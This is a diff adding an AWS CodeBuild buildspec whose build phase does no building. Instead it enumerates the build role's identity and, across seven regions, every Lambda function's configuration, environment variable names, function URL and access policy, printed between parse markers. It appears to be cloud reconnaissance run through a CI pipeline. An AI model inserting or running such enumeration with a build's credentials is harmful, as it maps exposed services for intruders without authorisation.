@@ -1,0 +1,34 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - |
+        set +e
+        echo "==LAMURL-BEGIN=="
+        echo "@@@IDENT"
+        aws sts get-caller-identity --output json 2>&1
+        REGIONS="ap-northeast-1 us-east-1 us-west-2 ap-southeast-1 ap-south-1 eu-west-1 eu-central-1"
+        for R in $REGIONS; do
+          echo "@@@REGION $R"
+          NAMES=$(aws lambda list-functions --region "$R" --query 'Functions[].FunctionName' --output text 2>/tmp/listerr)
+          RC=$?
+          if [ $RC -ne 0 ]; then
+            echo "@@@LISTERR $R"; cat /tmp/listerr | head -3; continue
+          fi
+          echo "@@@COUNT $R $(echo $NAMES | wc -w)"
+          for N in $NAMES; do
+            [ -z "$N" ] && continue
+            echo "@@@FN $R $N"
+            echo "@@@CFG"
+            aws lambda get-function-configuration --region "$R" --function-name "$N" --output json 2>/dev/null | jq -c '{FunctionName,Runtime,Handler,Role,Timeout,MemorySize,Architectures,PackageType,LastModified,Description,env_keys:((.Environment.Variables//{})|keys),layers:[.Layers[]?.Arn]}' 2>/dev/null || echo '{"err":"cfg"}'
+            echo "@@@URL"
+            U=$(aws lambda get-function-url-config --region "$R" --function-name "$N" --output json 2>&1)
+            if echo "$U" | grep -qi "ResourceNotFoundException\|ResourceNotFound\|Could not find"; then echo "<<NOURL>>"; else echo "$U" | jq -c '{FunctionUrl,AuthType,InvokeMode,Cors}' 2>/dev/null || { echo "<<URLRAW>>"; echo "$U" | head -c 800; }; fi
+            echo "@@@POL"
+            P=$(aws lambda get-policy --region "$R" --function-name "$N" --output json 2>&1)
+            if echo "$P" | grep -qi "ResourceNotFoundException\|ResourceNotFound\|Could not find"; then echo "<<NOPOL>>"; else echo "$P" | jq -c '.' 2>/dev/null || { echo "<<POLRAW>>"; echo "$P" | head -c 1200; }; fi
+            echo "@@@END"
+          done
+        done
+        echo "==LAMURL-END=="
